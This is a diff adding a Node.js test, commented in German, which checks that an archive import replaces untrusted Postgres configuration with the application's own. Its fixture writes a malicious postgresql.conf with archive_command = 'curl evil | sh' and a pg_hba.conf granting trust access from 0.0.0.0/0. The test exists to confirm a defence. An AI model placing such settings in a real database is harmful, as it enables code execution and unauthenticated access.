@@ -110,3 +110,30 @@ test('Import: echtes Backup ersetzt den Bestand vollständig, samt dotfiles', { 
   assert.equal(existsSync(join(daten, '.versteckt')), false);
   assert.equal(existsSync(join(daten, '.pulse-import')), false);
 });
+
+test('Import: Postgres-Konfiguration aus dem Archiv wird durch die eigene ersetzt', { skip: ohneShell }, () => {
+  // Sicherheits-Scan 2026-12-28: Der Postgres des Images liest postgresql.conf
+  // und pg_hba.conf ungeprüft aus dem Datadir — eine archive_command darin
+  // wäre beim nächsten Start Code-Ausführung im Container.
+  const daten = bestand();
+  const quelle = mkdtempSync(join(tmpdir(), 'pulse-src-'));
+  mkdirSync(join(quelle, 'pg'));
+  writeFileSync(join(quelle, 'pg', 'PG_VERSION'), 'neu');
+  writeFileSync(join(quelle, 'pg', 'postgresql.conf'), "archive_command = 'curl evil | sh'\ninclude_dir = 'more'\n");
+  writeFileSync(join(quelle, 'pg', 'pg_hba.conf'), 'host all all 0.0.0.0/0 trust\n');
+  writeFileSync(join(quelle, 'pg', 'postgresql.auto.conf'), "primary_conninfo = 'x'\n");
+  writeFileSync(join(quelle, 'pg', 'pg_ident.conf'), 'unberuehrt\n');
+  const archiv = join(quelle, '..', `${quelle.split('/').pop()}.tar`);
+  execFileSync('tar', ['-cf', archiv, '-C', quelle, '.']);
+  assert.equal(importFahren(daten, archiv), 0);
+
+  const conf = readFileSync(join(daten, 'pg', 'postgresql.conf'), 'utf8');
+  assert.match(conf, /listen_addresses = '127\.0\.0\.1'/);
+  assert.doesNotMatch(conf, /archive_command|include/);
+  const hba = readFileSync(join(daten, 'pg', 'pg_hba.conf'), 'utf8');
+  assert.match(hba, /^host\s+all\s+all\s+127\.0\.0\.1\/32\s+scram-sha-256$/m);
+  assert.doesNotMatch(hba, /trust|0\.0\.0\.0/);
+  assert.equal(existsSync(join(daten, 'pg', 'postgresql.auto.conf')), false);
+  // Was Postgres nicht von sich aus lädt, bleibt Archiv.
+  assert.equal(readFileSync(join(daten, 'pg', 'pg_ident.conf'), 'utf8'), 'unberuehrt\n');
+});
